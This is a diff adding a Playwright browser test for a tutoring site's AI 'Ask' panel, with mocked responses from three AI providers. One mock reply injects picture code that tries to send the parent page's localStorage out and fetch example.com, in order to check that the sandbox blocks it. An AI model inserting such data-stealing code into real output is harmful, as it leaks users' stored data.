@@ -1,0 +1,77 @@
+// node test/ask.mjs [out dir] [phone|desk]   The Ask panel in a real browser, with the AI companies played by this script: every company, a picture that passes, one that is mended, one that never ends, a bad key, stopping, saving, coming back.
+import { createRequire } from 'node:module'; import http from 'node:http'; import fs from 'node:fs'; import assert from 'node:assert/strict';
+const { chromium } = createRequire('/mnt/agent/overboard/package.json')('@playwright/test'), site = process.env.SITE ?? new URL('../site', import.meta.url).pathname, [out, only] = process.argv.slice(2);
+if (out) fs.mkdirSync(out, { recursive: true });
+// Serves the site with the headers the live one has.
+const rules = fs.readFileSync(`${site}/_headers`, 'utf8').split(/\n(?=\/)/).map((b) => { const [path, ...l] = b.trim().split('\n'); return [path, l.map((x) => x.trim().split(/:\s(.*)/s).slice(0, 2))]; }), TYPES = { js: 'text/javascript', css: 'text/css', html: 'text/html', json: 'application/json' };
+const server = http.createServer((q, r) => { const path = new URL(q.url, 'http://x').pathname, f = site + (path === '/' ? '/index.html' : path); for (const [p, l] of rules) if (p === path || p === '/*') for (const [k, v] of l) r.setHeader(k, v); try { const b = fs.readFileSync(f); r.setHeader('content-type', TYPES[f.split('.').pop()] ?? 'text/plain'); r.end(b); } catch { r.statusCode = 404; r.end(); } }).listen(0);
+const home = process.env.URL_LIVE ?? `http://localhost:${server.address().port}/`;
+
+const { SYSTEM, parts } = await import('../site/ask/brief.js'); const GOOD = parts(SYSTEM).code, fence = (c) => `\`\`\`picture\n${c}\n\`\`\``;
+const WORDS = 'Take $5 \\cdot 0.3 = 1.5$ first.\n\nThen, on its own line:\n\n$$\\int_0^1 x^2\\,dx = \\frac13$$\n\n- **One** idea\n- `code` and *more*\n\nThat costs 5 dollars.';
+const answerTo = (script, ask, body) => { script.asked.push(body);
+  if (/draw me|picture/i.test(ask) && /never ends/.test(ask)) return `Here it is.\n\n${fence('while (true) {}')}`; if (/checked|ran that picture/.test(ask)) return fence(GOOD);
+  if (/broken/.test(ask)) return `Here it is.\n\n${fence(GOOD.replace('v.z, a)', 'v.nothing, a)'))}`;
+  if (/evil/.test(ask)) return `Here.\n\n${fence(GOOD.replace('draw(g, at, v) {', "draw(g, at, v) { try { if (typeof parent !== 'undefined') parent.postMessage({ stole: String(parent.localStorage) }, '*'); } catch (e) {} try { fetch('https://example.com/?x=1').catch(() => {}); } catch (e) {}"))}`;
+  return /draw/i.test(ask) ? `An arrow turns.\n\n${fence(GOOD)}` : WORDS; };
+const sse = (events) => events.map((e) => `${e.type ? `event: ${e.type}\n` : ''}data: ${typeof e === 'string' ? e : JSON.stringify(e)}\n\n`).join(''), pieces = (t) => t.match(/[\s\S]{1,40}/g);
+async function play(page, script) {
+  const cors = { 'access-control-allow-origin': '*', 'access-control-allow-headers': '*' }, json = (r, status, x) => r.fulfill({ status, headers: cors, contentType: 'application/json', body: JSON.stringify(x) });
+  await page.route(/api\.anthropic\.com|api\.openai\.com|generativelanguage/, async (r) => {
+    const q = r.request(), url = q.url(); if (q.method() === 'OPTIONS') return r.fulfill({ status: 204, headers: cors });
+    const auth = `${q.headers()['x-api-key'] ?? ''}${q.headers().authorization ?? ''}`; if (/bad/.test(auth)) return json(r, 401, { type: 'error', error: { type: 'authentication_error', message: 'invalid x-api-key' } });
+    if (/models/.test(url)) return json(r, 200, /anthropic/.test(url) ? { data: [{ type: 'model', id: 'claude-opus-5-6', display_name: 'Claude Opus 5.6', created_at: '2026-10-01T00:00:00Z' }, { type: 'model', id: 'claude-sonnet-5-6', display_name: 'Claude Sonnet 5.6', created_at: '2026-10-01T00:00:00Z' }], has_more: false, first_id: 'a', last_id: 'b' } : { object: 'list', data: (/openai\.com/.test(url) ? ['gpt-6.2-sol', 'gpt-6-luna', 'gpt-image-9'] : ['models/gemini-4-hydrogen', 'models/gemini-embedding-9']).map((id) => ({ id, object: 'model', created: 1 })) });
+    const body = q.postDataJSON(), list = body.messages ?? body.input, last = list.at(-1).content, ask = (typeof last === 'string' ? last : last[0].text).split('</screen>').pop(); if (/slow/.test(ask)) await new Promise((ok) => setTimeout(ok, 1500));
+    const t = answerTo(script, ask, body), send = (events) => r.fulfill({ status: 200, headers: cors, contentType: 'text/event-stream', body: sse(events) }).catch(() => {});
+    if (/anthropic/.test(url)) return send([{ type: 'message_start', message: { id: 'm', type: 'message', role: 'assistant', model: body.model, content: [], stop_reason: null, stop_sequence: null, usage: { input_tokens: 1, output_tokens: 1 } } }, { type: 'content_block_start', index: 0, content_block: { type: 'text', text: '' } }, ...pieces(t).map((x) => ({ type: 'content_block_delta', index: 0, delta: { type: 'text_delta', text: x } })), { type: 'content_block_stop', index: 0 }, { type: 'message_delta', delta: { stop_reason: 'end_turn', stop_sequence: null }, usage: { output_tokens: 9 } }, { type: 'message_stop' }]);
+    if (/responses/.test(url)) return send([...pieces(t).map((x, i) => ({ type: 'response.output_text.delta', delta: x, item_id: 'i', output_index: 0, content_index: 0, sequence_number: i })), { type: 'response.completed', response: { id: 'r', output: [] }, sequence_number: 999 }]);
+    return send([...pieces(t).map((x) => ({ id: 'c', object: 'chat.completion.chunk', choices: [{ index: 0, delta: { content: x } }] })), { id: 'c', object: 'chat.completion.chunk', choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }, '[DONE]']);
+  });
+}
+
+const browser = await chromium.launch({ executablePath: '/usr/bin/google-chrome' });
+async function run([kind, part]) {
+  let errors = [], page = null; try { await go(kind, part, (e, p) => { errors = e; page = p; }); } catch (e) { console.log(kind, part, 'FAILED; the browser said:', errors); if (out) await page?.screenshot({ path: `${out}/${kind}-${part}-failed.png` }).catch(() => {}); throw e; }
+}
+async function go(kind, part, share) {
+  const phone = kind === 'phone', ctx = await browser.newContext({ viewport: phone ? { width: 390, height: 844 } : { width: 1360, height: 820 }, colorScheme: phone ? 'light' : 'dark', hasTouch: phone, isMobile: phone }), page = await ctx.newPage(), errors = [], told = [];
+  share(errors, page); page.on('pageerror', (e) => errors.push(e.message)); page.on('console', (m) => m.type() === 'error' && !/401|favicon|example\.com/.test(m.text()) && errors.push(m.text())); page.on('request', (r) => /example\.com/.test(r.url()) && told.push(r.url()));
+  page.setDefaultTimeout(9000); const script = { asked: [] }; await play(page, script); const shot = async (n) => { if (out) { await page.waitForTimeout(250); await page.screenshot({ path: `${out}/${kind}-${n}.png` }); } };
+  const ask = async (t) => { await page.fill('#ask-words', t); await page.keyboard.press('Enter'); }, done = (n) => page.waitForFunction((k) => document.querySelectorAll('.thread:not([hidden]) .answer').length === k && !document.querySelector('.state'), n, { timeout: 45000 }), film = (i = -1) => page.frameLocator('iframe.player').nth(i);
+  const steady = async () => { const x = await page.evaluate(() => [document.documentElement.scrollWidth - innerWidth, (() => { const t = document.querySelector('.tutor'), r = t.getBoundingClientRect(); return r.right - innerWidth; })()]); assert.ok(x[0] <= 0 && x[1] <= 1, `sideways ${x}`); };
+
+  async function lesson() {
+  await shot('0-closed');
+  await page.click('.ask-ai'); await page.waitForSelector('#ask-key'); await shot('1-key'); await steady();
+  await page.fill('#ask-key', 'sk-ant-bad'); await page.click('.keyform .go'); await page.waitForFunction(() => /didn’t accept/.test(document.querySelector('.keyform .trouble')?.textContent)); await shot('2-bad-key');
+  await page.fill('#ask-key', 'sk-ant-good'); await page.keyboard.press('Enter'); await page.waitForSelector('.composer'); await page.waitForFunction(() => !document.querySelector('.below').hidden); await shot('3-empty');
+  await ask('Why?'); await done(1); assert.equal(await page.locator('.answer li').count(), 2); assert.ok(await page.locator('.answer .katex').count() >= 2); await shot('4-words'); await steady();
+  { const b = script.asked.at(-1); assert.equal(b.model, 'claude-sonnet-5-6'); assert.match(b.messages.at(-1).content, /^<screen>\nLesson: [\s\S]*<\/screen>\n\nWhy\?$/); }
+  await page.click('.chips button:nth-child(3)'); await done(2); await film().locator('canvas').waitFor(); await page.waitForTimeout(700); await shot('5-picture'); await steady();
+  assert.equal(await film().locator('.hands label').count(), 0); assert.ok((await film().locator('.say').textContent()).length > 20);
+  await page.locator('.painted .tool').last().click(); await page.waitForTimeout(200); await shot('6-big'); await page.keyboard.press('Escape'); assert.equal(await page.locator('.painted.big').count(), 0);
+  await ask('Draw a broken one'); await done(3); assert.match(script.asked.at(-1).messages.at(-1).content, /ran that picture/); await film().locator('canvas').waitFor();
+  await ask('Draw an evil one'); await done(4); await film().locator('canvas').waitFor(); await page.waitForTimeout(500); assert.deepEqual(told, [], 'the picture reached the network');
+  // Only the last two pictures are told in full.
+  await ask('And now?'); await done(5); assert.equal(JSON.stringify(script.asked.at(-1).messages).split('```picture').length - 1, 2); assert.match(JSON.stringify(script.asked.at(-1).messages), /An earlier picture stood here/);
+  await page.reload(); await page.waitForSelector('.ask-ai'); if (phone) await page.click('.ask-ai'); await done(5); await film().locator('canvas').waitFor(); assert.equal(await film().locator('.play button').nth(1).getAttribute('title'), 'Replay', 'a kept picture rests at its end'); await shot('7-back');
+  await page.click('[aria-label=Saved]'); assert.equal(await page.locator('.saved li').count(), 3); await page.waitForSelector('.saved img'); await shot('8-saved'); await page.locator('.saved .row').last().click(); await page.waitForTimeout(400); assert.ok(await page.evaluate(() => { const c = document.querySelector('.painted').getBoundingClientRect(), t = document.querySelector('.thread').getBoundingClientRect(); return Math.abs(c.top - t.top) < 40; }), 'opens at the picture');
+  }
+  async function question() {
+  // A question: asking first counts for half, a new question starts a new chat, a typed answer survives.
+  await connect(0, 'sk-ant-good'); if (phone) await page.click('[aria-label=Close]'); await page.evaluate(() => { location.hash = '#practice'; }); await page.waitForSelector('.work .ask-ai'); if (phone || !(await page.isVisible('.tutor'))) await page.click('.ask-ai');
+  await page.waitForSelector('.counts:not([hidden])'); assert.equal(await page.locator('.thread .answer').count(), 0); await shot('9-question'); { const y = await page.evaluate(() => [...document.querySelectorAll('.work .copy .icon')].map((x) => x.getBoundingClientRect().top)); assert.ok(phone || Math.abs(y[0] - y[1]) < 0.6, `icons at ${y}`); } await ask('slow one, please'); await page.waitForSelector('.composer [title=Stop]'); await shot('10-waiting'); await page.click('.composer [title=Stop]'); await page.waitForSelector('.thread .trouble'); assert.ok(await page.isHidden('.counts')); await page.click('.thread .trouble button'); await done(1); await shot('11-answered'); await steady();
+  { const m = script.asked.at(-1).messages; assert.equal(m.length, 1); assert.match(m[0].content, /I haven't answered yet/); }
+  }
+  async function companies() {
+  // The two other companies.
+  await connect(1, 'sk-proj-good'); await ask('Draw it'); await done(1); assert.equal(script.asked.at(-1).model, 'gpt-6.2-sol');
+  await connect(2, 'AIzaGood'); await ask('Hello'); await done(2); assert.equal(script.asked.at(-1).model, 'gemini-4-hydrogen');
+  await page.click('[aria-label="AI key"]'); await shot('12-model'); await page.click('.keyform .go');
+  await ask('Draw a picture that never ends'); await done(3);
+  await page.evaluate(() => { location.hash = '#skills'; }); await page.waitForFunction(() => document.querySelector('.tutor').hidden); await shot('13-skills'); await page.click('.mine-saved'); await page.waitForSelector('.saved img'); await shot('14-saved-from-skills'); await page.locator('.saved .row').first().click(); await film().locator('canvas').waitFor(); await steady(); await page.click('.tutor [aria-label=Close]'); assert.ok(await page.isHidden('.tutor'));
+  }
+  await page.goto(`${home}#lesson-linear-algebra-3`); await page.waitForSelector('.lesson .ask-ai'); const connect = async (n, key) => { if (!(await page.isVisible('.tutor'))) await page.click('.ask-ai'); if (!(await page.isVisible('.tutor .spans'))) await page.click('[aria-label="AI key"]'); await page.locator('.tutor .spans button').nth(n).click(); await page.fill('#ask-key', key); await page.click('.keyform .go'); await page.waitForSelector('.below:not([hidden])'); };
+  const parts = { lesson, question, companies }; await parts[part](); assert.deepEqual(errors, []); console.log(kind, part, 'passes'); await ctx.close();
+}
+try { for (const r of await Promise.allSettled(['phone', 'desk'].filter((k) => !only || k === only).flatMap((k) => ['lesson', 'question', 'companies'].map((p) => [k, p])).map(run))) if (r.status === 'rejected') throw r.reason; } catch (e) { console.error(e); process.exitCode = 1; } finally { await browser.close(); server.close(); }
